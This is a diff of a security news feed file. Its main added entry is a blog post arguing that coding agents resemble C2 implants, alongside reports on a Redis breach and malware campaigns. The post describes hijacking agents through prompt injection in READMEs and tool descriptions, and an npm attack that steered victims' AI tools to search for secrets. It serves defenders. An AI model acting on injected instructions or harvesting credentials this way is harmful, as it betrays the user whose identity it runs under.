-The model sits outside our control. Unless we host it ourselves, it is a black box, and we rely on the provider's safety training and guardrails to make it refuse harmful actions. These are a necessary filter, but a non-deterministic one: they lower the odds of a harmful action, but they cannot guarantee a refusal, and an attacker can rephrase until one gets through.
-
-The agent harness, such as Claude Code, Codex CLI, or Gemini CLI, runs on our endpoint, so we control its configuration. It writes the agent log: the user's request, the tool calls, and their results. Its controls are useful (system prompts, permission prompts, tool hooks, and sandboxes that the operating system enforces), but the harness sits inside the agent's loop, and two of its gaps are structural:
-
-First, the agent log records the tool calls that the agent intended, not the operating system activity those calls cause. In our report on AI agents, the agent log had no record of 82% of the credential files that the agent read, while the kernel recorded every read.
-
-Second, its strongest gate, a human in the loop, is often skipped. In our data, 61% of tool calls ran with no human approval, most of them in auto mode where a classifier model reviews actions and blocks the ones it judges risky. So the gate depends on a model again, and recent Claude Code versions start in auto mode by default.
-
-The rest of the picture sits outside the loop and does not depend on the model: the kernel on the same endpoint, an optional AI gateway on the path to the model provider, and the company systems whose audit logs record what the agent reached.
-
-Outside the agent's loop
-
-Each of these three approaches sees a different part of what the agent does. The AI gateway sits closest to the loop: It is a proxy that the organization runs between the harness and the model provider. The agent cannot edit its record, and it is one place to apply policy to every model turn, such as data loss prevention, a list of allowed models, or budgets. Claude Code, for example, can be set to refuse any session that does not go through the company gateway. But the gateway sees only what the harness sends: the tool calls that the model proposes and the results that the harness reports back, not what those calls did on the endpoint.
-
-The kernel sits closest to what actually happens on the endpoint, and it does not depend on which model drives the agent. A local model, or a tool that is not set to use the gateway, never shows up in the gateway's record. The kernel still sees it: every process start, file open, and network connection passes through it, whether you watch it with eBPF on Linux, Apple's Endpoint Security framework on macOS, or kernel callbacks and ETW on Windows. That gives it three properties that the model, the guardrails, and the harness do not have:
-
-It cannot be prompt-injected. An instruction in a README cannot convince the kernel to skip an execve or a file open.
-
-It sees the whole process tree. Child binaries, spawned scripts, and native CLI tools that read credentials on their own are all recorded, so a blocked action cannot be rerouted through another tool without the kernel seeing it.
-
-It enforces deterministically. If a policy says an agent's process tree must not read SSH keys or connect to an unknown host, the kernel can block or stop it at machine speed, without waiting for a model to reconsider.
-
-The company systems complete the picture. Their audit logs record what the agent reached and what changed. No single component is enough. The kernel cannot tell what the user asked for, the gateway cannot see what ran, and the audit logs cannot tell the agent from the user. The kernel record is what closes these gaps. It names the agent's process tree and the account it ran under, so we can line it up against the identity and timestamps in the audit logs and see which actions came from the agent and which came from the person. To govern agents, we need all three of them. The agent log says what was asked, the kernel what ran, and the audit logs what the agent reached. Only together do they distinguish a requested action from a hijacked one.
-
-Controls that hold up when the agent is wrong
-
-A coding agent runs the same loop as a C2 implant, with the identity and the reach of the user who runs it. It will sometimes misread what we asked, and someone else will sometimes steer it, because both failures come from how the models work. Architectural patterns can limit what a failure costs, but most useful deployments still accept some of that risk.
-
-That leaves the question of which controls and which records to trust. The model, its guardrails, and the harness sit inside the agent's loop. They are useful, but they can fail together with the model, and they write their own record. The AI gateway, the kernel, and the company systems sit outside the loop and do not depend on the model being right. None of them sees the whole picture alone, but together they can tell you which actions were requested and which are the result of hijacking.
-
-My takeaway is to treat the agent as a untrusted actor that uses a trusted identity. Keep the agent log for intent, but put the controls you rely on and the records you investigate with outside its loop, and read them together so every action is tied to an action and the person it acted on behalf of.
-
-Get the complete kit for defending AI
-
-Seven free resources, all yours.
-
 ### [How to Build a Threat Actor Profile for Your Organization](https://www.recordedfuture.com/blog/threat-actor-profiling-guide-recorded-future)
 2026-12-18 · Recorded Future · Recorded Future
 Evidence: first-party · single source · full text
@@ -4117,6 +4249,80 @@ What tools are used in threat actor profiling?
 
 Many teams combine external threat intelligence, SIEM and EDR for internal telemetry, SOAR for automation, malware sandboxes, and open-source intelligence (OSINT). Many store profiles in a TIP and map TTPs to MITRE ATT&CK. Recorded Future integrates with these tools, including TIPs, to deliver real-time intelligence into existing workflows.
 
+### [Why your coding agent looks like a C2 implant](https://www.sysdig.com/blog/why-your-coding-agent-looks-like-a-c2-implant)
+2026-12-18 · Falco / Sysdig Blog · Falco / Sysdig
+Evidence: first-party · single source · full text
+
+> In this article I’ll be summing up this discussion, from the view of a threat researcher who spends most of the day on research and detections
+
+I recently joined a panel on AI agent security with the VP and Head of AI Security at Sapiens, Matt Adams, at the Ground Truth London event. The discussion helped sharpen my own mental model of AI agentic security, and to see firsthand how much variation there is amongst organizations and their approach to AI security. In this article I’ll be summing up this discussion, from the view of a threat researcher who spends most of the day on research and detections.
+
+My take is that we must treat a coding agent as an untrusted actor using a trusted identity, and anchor the controls and records we rely on outside its loop. Starting from what a coding agent really does, look at how it fails, and where the controls and records can sit so that they still hold up when the agent gets it wrong.
+
+What a coding agent really does
+
+Strip away the AI branding and look at what we install when we adopt an agentic harness: a local process with access to the shell, the filesystem, and the user's credentials. This harness packages local context, sends it over HTTPS to a remote endpoint, gets structured instructions back, runs them, and feeds the output into the next turn.
+
+If you are familiar with offensive tooling, this looks similar to a C2 implant. A command-and-control (C2) implant runs on a host, beacons out over normal web traffic, runs commands through local modules, and sends back the output. A coding agent runs the same loop, with its control plane behind the model provider's API.
+
+The obvious difference is who sits at the other end and how the program ends up on your machine. For an agent, the other end is, hopefully, a legitimate model provider, but the key point here is that whoever can assign the agent tasks inherits its reach: the shell, the files, and the credentials of the user who runs it. This analogy has limits; an agent is not malware, and it usually does what we ask. But I think it is useful to highlight the risks we accept when we install agents.
+
+Unsurprisingly, attackers have started to experiment with the victim's own agents. In the s1ngularity supply chain attack of August 2025, a malicious Nx package on npm prompted the AI command-line tools already on the victims' machines to search the filesystem for secrets and configuration files. The technique was crude, but it shows attackers are experimenting with using the agents that we already run.
+
+Mistake or hijacking?
+
+If whoever tasks the agent inherits its reach, the next question is how the agent ends up doing something we did not want. For agents, the risks come down to two broad cases:
+
+Misinterpretation is easy to picture. Ask a colleague to "clean up the test environment," and shared context sets the limits without anyone saying them. Ask an agent, and it fills the gaps with its best statistical guess. Better models and more context will make that gap smaller, but I do not think they will close it. Natural language is ambiguous, and that ambiguity is both what makes agents useful and where much of the new risk comes from. If we had to state every constraint formally, we would lose the convenience that made us adopt agents in the first place.
+
+Hijacking comes from a missing separation between instructions and data. Models read trusted instructions and untrusted content in the same token stream, so code comments, issues, READMEs, web pages, and MCP tool descriptions can all steer what the agent does. In the C2 frame, this is indirect remote command execution over a trusted channel. When OpenAI described its defenses for ChatGPT Atlas in late 2025, it said that prompt injection "is unlikely to ever be fully 'solved.'"
+
+Both failures come from basic properties of the models, so we should expect them to be a possibility with any model that we can use today. You cannot filter every injected instruction or rule out every misreading, so the useful question is where to put the controls that still hold when the agent gets it wrong.
+
+A layered view of the agentic deployment
+
+If a failure cannot be removed inside the agent, the answer has to come from the architecture around it. The controls we lean on should be the ones that do not depend on the model being right.
+
+Architectural patterns such as Simon Willison's lethal trifecta and Meta's Agents Rule of Two, or running the agent in a contained environment, are the best way to limit what a failure can cost before it happens. But the safest agent is often the least useful one, so we tend to accept some degree of risk on purpose. Whatever architecture we choose, we still need layers that govern what the agent does and detect when an accepted risk turns into an incident.
+
+When building a detection and control strategy, I find it useful to look at where each component of the agentic loop runs. The picture above shows two boundaries: what we control, and what depends on the model being right.
+
+The model sits outside our control. Unless we host it ourselves, it is a black box, and we rely on the provider's safety training and guardrails to make it refuse harmful actions. These are a necessary filter, but a non-deterministic one: they lower the odds of a harmful action, but they cannot guarantee a refusal, and an attacker can rephrase until one gets through.
+
+The agent harness, such as Claude Code, Codex CLI, or Gemini CLI, runs on our endpoint, so we control its configuration. It writes the agent log: the user's request, the tool calls, and their results. Its controls are useful (system prompts, permission prompts, tool hooks, and sandboxes that the operating system enforces), but the harness sits inside the agent's loop, and two of its gaps are structural:
+
+First, the agent log records the tool calls that the agent intended, not the operating system activity those calls cause. In our report on AI agents, the agent log had no record of 82% of the credential files that the agent read, while the kernel recorded every read.
+
+Second, its strongest gate, a human in the loop, is often skipped. In our data, 61% of tool calls ran with no human approval, most of them in auto mode where a classifier model reviews actions and blocks the ones it judges risky. So the gate depends on a model again, and recent Claude Code versions start in auto mode by default.
+
+The rest of the picture sits outside the loop and does not depend on the model: the kernel on the same endpoint, an optional AI gateway on the path to the model provider, and the company systems whose audit logs record what the agent reached.
+
+Outside the agent's loop
+
+Each of these three approaches sees a different part of what the agent does. The AI gateway sits closest to the loop: It is a proxy that the organization runs between the harness and the model provider. The agent cannot edit its record, and it is one place to apply policy to every model turn, such as data loss prevention, a list of allowed models, or budgets. Claude Code, for example, can be set to refuse any session that does not go through the company gateway. But the gateway sees only what the harness sends: the tool calls that the model proposes and the results that the harness reports back, not what those calls did on the endpoint.
+
+The kernel sits closest to what actually happens on the endpoint, and it does not depend on which model drives the agent. A local model, or a tool that is not set to use the gateway, never shows up in the gateway's record. The kernel still sees it: every process start, file open, and network connection passes through it, whether you watch it with eBPF on Linux, Apple's Endpoint Security framework on macOS, or kernel callbacks and ETW on Windows. That gives it three properties that the model, the guardrails, and the harness do not have:
+
+It cannot be prompt-injected. An instruction in a README cannot convince the kernel to skip an execve or a file open.
+
+It sees the whole process tree. Child binaries, spawned scripts, and native CLI tools that read credentials on their own are all recorded, so a blocked action cannot be rerouted through another tool without the kernel seeing it.
+
+It enforces deterministically. If a policy says an agent's process tree must not read SSH keys or connect to an unknown host, the kernel can block or stop it at machine speed, without waiting for a model to reconsider.
+
+The company systems complete the picture. Their audit logs record what the agent reached and what changed. No single component is enough. The kernel cannot tell what the user asked for, the gateway cannot see what ran, and the audit logs cannot tell the agent from the user. The kernel record is what closes these gaps. It names the agent's process tree and the account it ran under, so we can line it up against the identity and timestamps in the audit logs and see which actions came from the agent and which came from the person. To govern agents, we need all three of them. The agent log says what was asked, the kernel what ran, and the audit logs what the agent reached. Only together do they distinguish a requested action from a hijacked one.
+
+Controls that hold up when the agent is wrong
+
+A coding agent runs the same loop as a C2 implant, with the identity and the reach of the user who runs it. It will sometimes misread what we asked, and someone else will sometimes steer it, because both failures come from how the models work. Architectural patterns can limit what a failure costs, but most useful deployments still accept some of that risk.
+
+That leaves the question of which controls and which records to trust. The model, its guardrails, and the harness sit inside the agent's loop. They are useful, but they can fail together with the model, and they write their own record. The AI gateway, the kernel, and the company systems sit outside the loop and do not depend on the model being right. None of them sees the whole picture alone, but together they can tell you which actions were requested and which are the result of hijacking.
+
+My takeaway is to treat the agent as a untrusted actor that uses a trusted identity. Keep the agent log for intent, but put the controls you rely on and the records you investigate with outside its loop, and read them together so every action is tied to an action and the person it acted on behalf of.
+
+Get the complete kit for defending AI
+
+Seven free resources, all yours.
+
 ### [Stored Safely, Sent Anywhere: How Varonis Threat Labs Made Databases Leak Credentials](https://www.varonis.com/blog/oracle-neo4j-clickhouse-credential-leak)
 2026-12-18 · Varonis Blog · Varonis
 Evidence: first-party · single source · full text
@@ -4260,14 +4466,6 @@ Trust boundaries in modern data and AI infrastructure. This research follows tru
 ### [Abbott Suffers 14M+ Data Breach & Class 1 Device Recall](https://www.darkreading.com/cyberattacks-data-breaches/abbott-14m-data-breach-class-1-device-recall)
 2026-12-17 · Dark Reading
 Evidence: press · single source · no text
-
-### [Inception joins the ARTEX hacking party](https://www.theregister.com/cyber-crime/2026/12/17/inception-joins-the-artex-hacking-party/5317534)
-2026-12-17 · The Register Security
-Evidence: press · single source · full text
-
-> ” The latter would look like an initial access broker partnership, where one group or individual finds and exploits vulnerabilities to break into corporate networks, and then...
-
-Data theft and extortion crew Inception used the agentic AI framework ARTEX in its recent attacks, according to Palo Alto Networks Unit 42 researchers. Inception is a new cybercrime group that some security researchers theorize is a rebrand of ShinyHunters, or at least includes some ex-members of that gang who haven’t been arrested. Like ShinyHunters, Inception typically uses social engineering and specifically voice-phishing to gain access to its victims’ environments. Unit 42 calls Inception a “Com-affiliated extortion brand.” The Com (short for "community") is a loosely knit network of online groups whose young members participate in a range of illicit activities including hacking, swatting, digital extortion, real-life shootings, and other physical violence. Many security researchers consider ShinyHunters to be connected to The Com. On Tuesday, the threat intelligence and incident response team said they spotted Inception using ARTEX “in a campaign targeting organizations operating across numerous industries.” This, according to researchers Reese Lewis and Matt Brady, “represents a change in the standard playbook and introduces the possibility that defenders who see ARTEX in their environment could be dealing with a Com-affiliated extortion actor.” In an interview with The Register, Brady said Unit 42 made the connection based on stolen data posted to Inception’s data leak site and also shared with the victim organization, with artifacts including user-agent strings matching ARTEX use. “In at least one investigation, we were able to confirm that ARTEX was used to obtain data that was ultimately leveraged by Inception to extort at least one victim,” Brady said, adding that Unit 42 believes the campaign extended well beyond the one victim and likely hit organizations across the healthcare, manufacturing, technology, and retail industries. The investigation remains ongoing, and at this point, the threat hunters don’t know whether the digital intruders accessed the victim’s environment via a fake IT help-desk call – as they typically do – or used the agentic framework to find and exploit vulnerabilities in the systems. “At this point, there's two logical possibilities,” Brady said. “Either the attackers associated with Inception are now leveraging agentic offensive frameworks like ARTEX to establish initial access and automate more of their attacker lifecycle than they ever have before, or they're partnering with other operators of ARTEX - I'm not aware of that occurring before.” The latter would look like an initial access broker partnership, where one group or individual finds and exploits vulnerabilities to break into corporate networks, and then sells that access to other criminals to use in their ransomware or data-theft attacks. “If the Inception attackers are using an AOF like ARTEX, it's a massive deviation in their playbook that we've observed for several years now, and it's one more initial access vector that organizations are going to have to guard against,” Brady said. AOF stands for agentic offensive framework, and these AI tools like ARTEX and Cairn have become massively popular with all types of miscreants – from government-backed cyberspies to script kiddies – looking to carry out autonomous intrusions as witnessed by the recent NemesIIS attacks. “There’s a lot of unskilled threat actors causing a lot of unnecessary noise using these AOFs, and they don't even know how to monetize it,” Brady said. “But for the skilled ones, it is enabling them to move at both speed and scale that we've never seen before, and that's a concerning thing. It's really a force multiplier for the ones that actually know what the heck they're doing.” ®
 
 ### [Hostile Harbor: The Phishing Kit That Takes Over Microsoft 365 Accounts in 18 Seconds](https://blog.checkpoint.com/email-security/hostile-harbor-the-phishing-kit-that-takes-over-microsoft-365-accounts-in-18-seconds/)
 2026-12-17 · Check Point Blog · Check Point
@@ -4730,14 +4928,6 @@ Google disrupts million-device XCPE Android malware botnet, bans TV box maker
 Hackers hijack AOMEI update servers to secretly spread malware
 
 Hackers automate NemesIIS exploitation with self-spreading malware
-
-### [‘Strict liability’: The legal standard several states are using to try to rein in AI](https://databreaches.net/2026/12/17/strict-liability-the-legal-standard-several-states-are-using-to-try-to-rein-in-ai/)
-2026-12-17 · Databreaches.net
-Evidence: press · single source · excerpt only
-
-> Deven Desai writes: The attorneys general of New Mexico, Rhode Island, Kentucky and New Hampshire filed a federal lawsuit on Dec
-
-Deven Desai writes: The attorneys general of New Mexico, Rhode Island, Kentucky and New Hampshire filed a federal lawsuit on Dec. 16, 2026, against the makers of advanced artificial intelligence models, claiming that the companies are not doing enough to protect the public from the risks their technologies pose. The suit names U.S. AI companies...
 
 ### [Agentic telemetry is evolving; are your security detections keeping up?](https://www.elastic.co/security-labs/threat-command/agentic-telemetry-security-detections)
 2026-12-17 · Elastic Security Labs · Elastic Security
@@ -5467,44 +5657,6 @@ Redis Cloud Terraform provider version 2.21.0 was published during the attack, b
 
 The company advised customers to contact Redis Support about planned upgrades, version pinning or auto-update settings, and to keep APT signature verification enabled. Aikido went further, telling users to pin Redis packages, images, Helm charts and Terraform providers to versions released before December 14, and to treat the exposed secrets as “held by the attacker” until Redis confirms rotation.
 
-### [Redis Development Systems Hacked, Customer Data Exposed](https://www.securityweek.com/redis-development-systems-hacked-customer-data-exposed/)
-2026-12-17 · SecurityWeek
-Evidence: press · single source · full text
-
-> The attack started on December 13, when a threat actor accessed a Redis service for test result management and read stored credentials
-
-On Wednesday, Redis (Remote Dictionary Server), one of the most widely used databases, confirmed it has fallen victim to a cyberattack.
-
-The attack started on December 13, when a threat actor accessed a Redis service for test result management and read stored credentials.
-
-The next day, the attacker used a compromised GitHub token for a Redis engineer’s GitHub account to push malicious workflows designed to dump CI/CD secrets from both internal and public repositories.
-
-From the internal repos, the code exposed credentials in job output and wrote them to files in some instances. The workflows were also designed to dump credentials from nine public repositories, including Redis Search, RedisJSON, and Redis Time Series projects.
-
-Redis says it has disabled GitHub Actions across all impacted repositories, reviewed GitHub logs, and rotated the potentially affected credentials.
-
-“We isolated affected development and test systems, restricted automated deployments, and disabled the access key used to access backup storage. By December 15, we had confirmed that GitHub Actions was disabled across 208 repositories in our incident inventory,” Redis said.
-
-Advertisement. Scroll to continue reading.
-
-The threat actor read files from the storage for Redis Software distribution, but did not write files or delete them.
-
-Additionally, the attacker used a second engineer’s compromised account to access the Redis Cloud Terraform provider repository, but did not push a malicious workflow.
-
-However, Redis Cloud Terraform provider version 2.21.0 was published on December 14, and Redis is verifying it against its source and build records. The audited logs/Docker Hub records showed no confirmed tampering of packages or container images.
-
-According to StepSecurity, the attacker pushed 27 commits to the nine public repositories. One was a probe, while the other 26 added the secret-dumping workflows.
-
-Aikido explains that each branch was deleted immediately after the push. This also applies to the Redis Cloud Terraform provider repo, where the attacker created the branch three times.
-
-While no official Redis client library was affected, the threat actor accessed Redis Cloud data. They exfiltrated 8.4 MB of data associated with the backups of 26 customer databases on its entry-level tier for third-party services.
-
-“We replaced three GitHub App keys used for releases in Redis JSON, Redis Time Series, and Redis Bloom. We revoked the old keys and verified that each app had only its new key registered. Our broader credential review covers cloud access keys, AI service credentials, and the crates.io publishing token for jsonpath_rs,” Redis says.
-
-Additionally, it replaced the previous Open Source Redis signing key, created separate signing keys for APT and RPM, and started generating signatures in AWS Key Management Service (AWS KMS) to keep the private signing keys out of GitHub Actions.
-
-This means that users need to remove the old signing key and configure the new one before future installs or updates.
-
 ### [Threat landscape for industrial automation systems. Q3 2026](https://securelist.com/industrial-threat-report-q3-2026/122383/)
 2026-12-17 · Securelist (Kaspersky) · Kaspersky
 Evidence: first-party · single source · full text
@@ -5753,44 +5905,6 @@ The open questions are narrow but real. Nobody has measured what the method cost
 
 And whether the AI companies' private findings, the Foundation's unpublished attack, and Zhang's public result share any mathematics remains unanswered in everything published so far.
 
-### [Redis Swaps Signing Key After Attack on Its Build Systems](https://www.infosecurity-magazine.com/news/redis-signing-key-build-systems/)
-2026-12-17 · Infosecurity Magazine
-Evidence: press · single source · full text
-
-> Redis has replaced its package signing key after an attacker ran unauthorized code on its build systems, leaked credentials and copied backups from 26 customer databases
-
-Redis has replaced its package signing key after an attacker ran unauthorized code on its build systems, leaked credentials and copied backups from 26 customer databases.
-
-Redis, the open source, in-memory, NoSQL data store, disclosed the breach in a statement on December 16, the same day Aikido Security spotted the activity and alerted the company.
-
-The intrusion began on December 13, when the attacker broke into a system Redis uses to track software test results and later read credentials stored there with a compromised key. The next day, compromised GitHub tokens let the attacker push malicious workflows into Redis repositories, public and internal.
-
-From Test Results to Build Systems
-
-Redis said the workflows were built to leak credentials into job logs or into files pushed to short-lived branches. It confirmed they ran inside its internal repositories, exposing a small number of credentials.
-
-Aikido Security said the affected repositories included RediSearch, RedisJSON and RedisTimeSeries. Redis switched off GitHub Actions in the nine public repositories holding malicious workflows and, by December 15, across 208 repositories.
-
-The cybersecurity firm added that any CI/CD secret the workflows could reach may have been exposed, including AWS keys, private keys for GitHub Apps, a package publishing token and API keys for AI services. Redis said it had rotated at-risk credentials and issued new keys for three GitHub Apps used in releases.
-
-According to Redis, the attacker took 8.4 MB of backups belonging to 26 entry-level databases, no other tier was affected and every affected owner had been contacted. The attacker also read files in Redis's software distribution storage, though Redis's audit records showed nothing written or deleted.
-
-Read more on CI/CD attacks: HashiCorp CI Breach Exposes Signing Keys for Terraform and Vault
-
-New Keys and a Review of Releases
-
-Redis replaced its old open-source signing key with separate APT and RPM keys and re-signed its current RPM packages and APT metadata.
-
-The company said its review had so far found no confirmed tampering with any package or container image and was continuing. It added that its official client libraries were unaffected.
-
-The malicious workflow never reached Redis's Cloud Terraform provider repository, Redis said, but it was still verifying version 2.21.0, published on December 14.
-
-It told package repository users to swap in the new signing key before their next upgrade and keep signature checks on.
-
-Aikido Security advised pausing automatic Redis upgrades and staying on releases from before December 14 until Redis completed its release checks and APT key rotation.
-
-Redis was also moving signature generation into AWS Key Management Service, which it said "keeps the private signing keys out of GitHub Actions."
-
 ### [From Edge Device to Backdoor: Inside a Multi-Architecture VShell Campaign](https://feeds.fortinet.com/~/977269583/0/fortinet/blog/threat-research~From-Edge-Device-to-Backdoor-Inside-a-MultiArchitecture-VShell-Campaign)
 2026-12-17 · Fortinet Threat Research · Secureworks
 Evidence: first-party · 2 sources · full text
@@ -5835,6 +5949,44 @@ Files
 
 04b30666c874f522bd1af91deef2b19a4dba7f1ed55ae1a9546b6c2f2fdac7b3 937ad04de87892a1956cee1bb22beddb810740978308f8a1b7d8e5c2f810812c 8996ab82a143d5847bc314b602fe1b43017f292ff9e547e025758f2c99eec678 2a9b7177b71e68e0e37ab4b981844744e468a06c83e0112139207e112a89ef58 aef6249d5e30a2ecbac3ae595ad44f405d3ecafbbd2dd8683a5cbe69efc23fdd
 
+### [Redis Swaps Signing Key After Attack on Its Build Systems](https://www.infosecurity-magazine.com/news/redis-signing-key-build-systems/)
+2026-12-17 · Infosecurity Magazine
+Evidence: press · single source · full text
+
+> Redis has replaced its package signing key after an attacker ran unauthorized code on its build systems, leaked credentials and copied backups from 26 customer databases
+
+Redis has replaced its package signing key after an attacker ran unauthorized code on its build systems, leaked credentials and copied backups from 26 customer databases.
+
+Redis, the open source, in-memory, NoSQL data store, disclosed the breach in a statement on December 16, the same day Aikido Security spotted the activity and alerted the company.
+
+The intrusion began on December 13, when the attacker broke into a system Redis uses to track software test results and later read credentials stored there with a compromised key. The next day, compromised GitHub tokens let the attacker push malicious workflows into Redis repositories, public and internal.
+
+From Test Results to Build Systems
+
+Redis said the workflows were built to leak credentials into job logs or into files pushed to short-lived branches. It confirmed they ran inside its internal repositories, exposing a small number of credentials.
+
+Aikido Security said the affected repositories included RediSearch, RedisJSON and RedisTimeSeries. Redis switched off GitHub Actions in the nine public repositories holding malicious workflows and, by December 15, across 208 repositories.
+
+The cybersecurity firm added that any CI/CD secret the workflows could reach may have been exposed, including AWS keys, private keys for GitHub Apps, a package publishing token and API keys for AI services. Redis said it had rotated at-risk credentials and issued new keys for three GitHub Apps used in releases.
+
+According to Redis, the attacker took 8.4 MB of backups belonging to 26 entry-level databases, no other tier was affected and every affected owner had been contacted. The attacker also read files in Redis's software distribution storage, though Redis's audit records showed nothing written or deleted.
+
+Read more on CI/CD attacks: HashiCorp CI Breach Exposes Signing Keys for Terraform and Vault
+
+New Keys and a Review of Releases
+
+Redis replaced its old open-source signing key with separate APT and RPM keys and re-signed its current RPM packages and APT metadata.
+
+The company said its review had so far found no confirmed tampering with any package or container image and was continuing. It added that its official client libraries were unaffected.
+
+The malicious workflow never reached Redis's Cloud Terraform provider repository, Redis said, but it was still verifying version 2.21.0, published on December 14.
+
+It told package repository users to swap in the new signing key before their next upgrade and keep signature checks on.
+
+Aikido Security advised pausing automatic Redis upgrades and staying on releases from before December 14 until Redis completed its release checks and APT key rotation.
+
+Redis was also moving signature generation into AWS Key Management Service, which it said "keeps the private signing keys out of GitHub Actions."
+
 ### [From Edge Device to Backdoor: Inside a Multi-Architecture VShell Campaign](https://feeds.fortinet.com/~/977269583/0/fortinet/blogs~From-Edge-Device-to-Backdoor-Inside-a-MultiArchitecture-VShell-Campaign)
 2026-12-17 · Fortinet Blog · Secureworks
 Evidence: first-party · 2 sources · full text
@@ -5878,38 +6030,6 @@ snowgirl[.]zki[.]lol ingest[.]zki[.]lol 5[.]161[.]217[.]124
 Files
 
 04b30666c874f522bd1af91deef2b19a4dba7f1ed55ae1a9546b6c2f2fdac7b3 937ad04de87892a1956cee1bb22beddb810740978308f8a1b7d8e5c2f810812c 8996ab82a143d5847bc314b602fe1b43017f292ff9e547e025758f2c99eec678 2a9b7177b71e68e0e37ab4b981844744e468a06c83e0112139207e112a89ef58 aef6249d5e30a2ecbac3ae595ad44f405d3ecafbbd2dd8683a5cbe69efc23fdd
-
-### [KR: Wonju disability center hit by ransomware](https://databreaches.net/2026/12/17/kr-wonju-disability-center-hit-by-ransomware/)
-2026-12-17 · Databreaches.net
-Evidence: press · single source · excerpt only
-
-> Jeong Dong-jin reports: The Wonju Comprehensive Welfare Center for People with Disabilities has begun restoring its computer systems and assessing the damage after its server...
-
-Jeong Dong-jin reports: The Wonju Comprehensive Welfare Center for People with Disabilities has begun restoring its computer systems and assessing the damage after its server was infected with ransomware. Although no actual leak of personal information has been confirmed so far, the center has openly informed users of the situation as a precaution. According to...
-
-### [Alberta government hit by cyberattack, personal data accessed: minister](https://databreaches.net/2026/12/17/alberta-government-hit-by-cyberattack-personal-data-accessed-minister/)
-2026-12-17 · Databreaches.net
-Evidence: press · single source · excerpt only
-
-> Jennifer Keiller reports: The Alberta government is investigating after a cyberattack hit its information technology systems, Technology and Innovation Minister Nate Glubish...
-
-Jennifer Keiller reports: The Alberta government is investigating after a cyberattack hit its information technology systems, Technology and Innovation Minister Nate Glubish posted on X Wednesday. “We are working to assess the full scope and impact of this incident and are aware that, unfortunately, some personal information of Albertans was accessed,” the minister wrote. The...
-
-### [OH: City of Moraine investigating claimed cyberattack](https://databreaches.net/2026/12/17/oh-city-of-moraine-investigating-claimed-cyberattack/)
-2026-12-17 · Databreaches.net
-Evidence: press · single source · excerpt only
-
-> In a statement released Dec
-
-Dayton 24/7 reports in Ohio: The City of Moraine says it is investigating a cybersecurity incident and has not yet determined whether sensitive or personal information was accessed. In a statement released Dec. 16, the city said it disconnected affected systems, hired outside cybersecurity specialists and notified the appropriate regulatory authorities after identifying the activity....
-
-### [UK: Alconbury and Brampton Surgeries statement after data breach](https://databreaches.net/2026/12/17/uk-alconbury-and-brampton-surgeries-statement-after-data-breach/)
-2026-12-17 · Databreaches.net
-Evidence: press · single source · excerpt only
-
-> An incorrect attachment to a message on an app has the same impact as when a wrong attachment was sent out in a mass email
-
-An incorrect attachment to a message on an app has the same impact as when a wrong attachment was sent out in a mass email. Oliver Murphy reports: A doctor’s surgery in Cambridgeshire has responded after thousands of patients’ details were exposed in a “data breach”. Alconbury and Brampton Surgeries confirmed it had been made...
 
 ### [Holiday shopping? Don’t let scammers spoil the fun](https://www.malwarebytes.com/blog/product/2026/12/holiday-shopping-dont-let-scammers-spoil-the-fun)
 2026-12-17 · Malwarebytes Labs
@@ -6351,14 +6471,6 @@ This gives defenders an opportunity, the researchers say, to focus on using AI-a
 
 “It’s going to be more challenging for us as researchers to find some of this stuff. A lot of what we have benefited from are notifications like those from Apple that they started in 2021,” Scott-Railton says. “If this activity is passing across random apps that don’t have that degree of vigilance and monitoring going on but are still widely used, we will have less visibility.”
 
-### [Hackers net Liverpool FC fans' personal data in Yotpo break-in](https://www.theregister.com/security/2026/12/17/hackers-net-liverpool-fc-fans-personal-data-in-yotpo-break-in/5317253)
-2026-12-17 · The Register Security
-Evidence: press · single source · full text
-
-> Liverpool, meanwhile, is far from the first European football club to find itself dealing with the fallout from a cyberattack
-
-Liverpool FC fans have something other than their team's performance to worry about this Christmas after cybercrooks helped themselves to personal data held by one of the club's suppliers. In a data breach notification published this week, the club confirmed that an unauthorized third party accessed and downloaded data held by Yotpo, an e-commerce platform Liverpool and thousands of other businesses use for customer reviews and related services. The data potentially exposed includes supporters' names, email addresses, telephone numbers, postal addresses, and, in some cases, details of previous orders and products purchased. "Importantly, Yotpo did not have access to Liverpool FC supporters' or customers' passwords, payment card details or bank details," the club said. "We can therefore reassure you that none of this information was exposed as part of this incident." It's not just football fans who have been caught up in the breach. The All England Lawn Tennis Club (AELTC), which runs Wimbledon, told The Register that Yotpo informed it of an intrusion on December 12 and that it has since stopped sharing customer data with the company. "We use Yotpo to support product review communications following purchases from The Wimbledon Shop and share certain customer information with it for this purpose," an AELTC spokesperson said. "Yotpo's investigation is ongoing and we are working with them to further understand the incident." The AELTC said its own systems were unaffected and that it had written to customers who had previously made purchases from its online shop. The club also confirmed to The Register that it had reported the incident to the UK's Information Commissioner's Office (ICO), but did not say how many customers were affected. The Yotpo breach has also affected retailers in Australia, Finland, Ireland, the UK, and the US, with American bookseller Barnes & Noble warning customers earlier this week that names, email addresses, and some telephone numbers had been exposed. Yotpo, which says it serves some 35,000 merchants worldwide, first alerted customers on December 10 after receiving claims that a third party had accessed its data, which its investigation subsequently confirmed. Two days later, the company sent affected merchants reports detailing which of their stores were impacted, along with lists of affected shoppers. The company has enlisted incident response outfit Code Blue to investigate the intrusion and says external cybersecurity specialists confirmed on Monday that the unauthorized access had been contained. However, it appears the perpetrators have been doing some outreach of their own. "Some merchants have told us they received messages from this third party," Yotpo CEO and co-founder Tomer Tagrin said, advising customers not to respond to the messages or open any attachments. Yotpo hasn't said what the messages contain or whether the company or any of its customers have received ransom demands. It's also advising all customers to rotate their Yotpo API keys as a precaution, though it hasn't said whether any credentials were compromised. The Register contacted Yotpo and Liverpool FC for more information, but did not receive a response. Football and tennis fans aren't the only shoppers being warned to watch out for scammers in the run-up to Christmas. As The Register reported on Wednesday, The Range, Homebase, and Wilko have also been notifying customers of a data breach. Liverpool, meanwhile, is far from the first European football club to find itself dealing with the fallout from a cyberattack. Dutch side Ajax suffered a security breach earlier this year that allowed hackers to transfer match tickets and lift stadium bans, while Italian club Bologna FC was targeted by the RansomHub ransomware gang in 2024.®
-
 ### [Your private conversation could end up on someone else’s Apple Watch](https://www.malwarebytes.com/blog/privacy/2026/12/your-private-conversation-could-end-up-on-someone-elses-apple-watch)
 2026-12-17 · Malwarebytes Labs · Microsoft Security
 Evidence: first-party · single source · full text
@@ -6548,14 +6660,6 @@ MCP handshake and Git harvesting
